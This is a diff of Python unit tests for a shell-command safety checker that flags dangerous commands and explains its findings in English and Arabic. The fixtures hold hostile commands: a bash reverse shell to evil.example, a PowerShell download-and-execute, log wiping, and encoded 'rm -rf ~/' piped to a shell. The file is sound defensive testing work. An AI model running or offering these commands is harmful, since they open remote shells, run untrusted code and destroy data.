@@ -559,6 +559,21 @@ class CommandLineTests(unittest.TestCase):
         self.assertEqual((len(finding["also"]), finding["left_out"]), (9, 20))
         self.assertIn("(and 20 more)", findings_text(command_check.CommandResult("high", [finding], []))[0])
 
+    def test_the_command_around_a_program_is_shown(self):
+        """A report once named "bash -i" only, and not the address that it opens. The reason can stand outside of the program."""
+        for command, system, program, reason in (("wget https://get.example/a.deb && sudo dpkg -i a.deb", "linux", "dpkg -i a.deb", "https://get.example/a.deb"),
+                                                 ("bash -c 'exec bash -i &>/dev/tcp/evil.example/4444 <&1'", "linux", "bash -i", "/dev/tcp/evil.example/4444"),
+                                                 ("sudo echo '' > /var/log/system.log", "linux", "echo", "> /var/log/system.log"),
+                                                 ("powershell IEX (New-Object Net.WebClient).DownloadString('https://evil.example/a.ps1')", "windows", "IEX", "https://evil.example/a.ps1"),
+                                                 ("sudo sh -c 'cd /tmp; wget https://get.example/a.sh; sudo sh a.sh'", "linux", "sh a.sh", "https://get.example/a.sh")):
+            for text in (command, "\n".join(("echo hello",) * 30 + (command,) + ("echo hello",) * 30)):
+                with self.subTest(text=text[:200]):
+                    result = check_command(text, system)
+                    finding = next(finding for finding in result.findings if finding["command"] == program)
+                    self.assertIs(finding["reason_shown"], True)
+                    self.assertEqual(len([shown for shown in finding["also"] if reason in shown]), 1, finding["also"])
+                    self.assertIn(reason, "".join(findings_text(result, "ar")))
+
     def test_a_report_says_when_something_is_missing(self):
         result = check_command(f"rm -rf ~/ {'x ' * 300}", "linux")
         self.assertTrue(result.findings[0]["shortened"])
@@ -569,20 +584,30 @@ class CommandLineTests(unittest.TestCase):
         self.assertIs(result.findings[0]["reason_shown"], False)
         self.assertIn("(shortened: the part that this is about is missing)", findings_text(result)[0])
         self.assertIn("(نص مختصر: لا يظهر فيه الجزء الذي يخص هذا التنبيه)", findings_text(result, "ar")[0])
+        result = check_command("echo hi\n" * 3000 + "echo \u202etxt.sh", "linux")  # too long to look for the reason
+        finding, = (finding for finding in result.findings if finding["id"] == "CMD-DISPLAY")
+        self.assertIsNone(finding["reason_shown"])
+        for language, says in (("en", "(the part that this is about may be missing)"), ("ar", "(قد لا يظهر هنا الجزء الذي يخص هذا التنبيه)")):
+            self.assertIn(says, findings_text(result, language)[result.findings.index(finding)])
 
     def test_the_reason_of_every_rule_in_a_long_command(self):
-        """Every example of every rule, with a lot of text in it: whoever reads only the report comes to the same finding."""
-        words = " ".join(f"w{number}" for number in range(300))
+        """Every example of every rule, alone, with a lot of text in it, and in a script: whoever reads only the report comes to the same finding."""
+        words, lines = " ".join(f"w{number}" for number in range(300)), f"echo {'hello ' * 20}\n" * 5
+
+        def is_found_in(report, rule, system):
+            # A sign stands for a line break, and for a character that nobody would see.
+            return any(rule == finding["id"] for shown in report for sign in "\n\u202e" for finding in check_command(shown.replace("\ufffd", sign).replace("****", "____"), system).findings)
+
         for rule in ACTIONS:
-            if rule["id"] == "CMD-DISPLAY":
-                continue  # what is wrong there are signs that no report shows
             for example in rule["dangerous"]:
                 command, system = (example, "linux") if isinstance(example, str) else example[:2]
-                for text in (f"{command} {words}", re.sub(r"\A(\S+)", lambda match: f"{match.group(1)} --note '{words}'", command)):
+                for text in (command, f"{command} {words}", re.sub(r"\A(\S+)", lambda match: f"{match.group(1)} --note '{words}'", command), f"{lines}{command}\n{lines}"):
                     for finding in check_command(text, system).findings:
                         if finding["source"] != "SigmaHQ" and finding["id"] != "CMD-UNREADABLE":
-                            with self.subTest(command=command, text=text[:40], shown=finding["command"][:300]):
-                                self.assertIsNot(finding["reason_shown"], False)
+                            report = [finding["command"], *finding["also"]]
+                            with self.subTest(command=command, text=text[:40], shown=[shown[:300] for shown in report]):
+                                self.assertIs(finding["reason_shown"], True)
+                                self.assertTrue(is_found_in(report, finding["id"], system))
 
     def test_decoded_commands_are_shown_and_marked(self):
         for command in ("echo cm0gLXJmIH4v | base64 -d | sh", "echo '/~ fr- mr' | rev | sh", "echo 726d202d7266207e2f | xxd -r -p | sudo bash"):
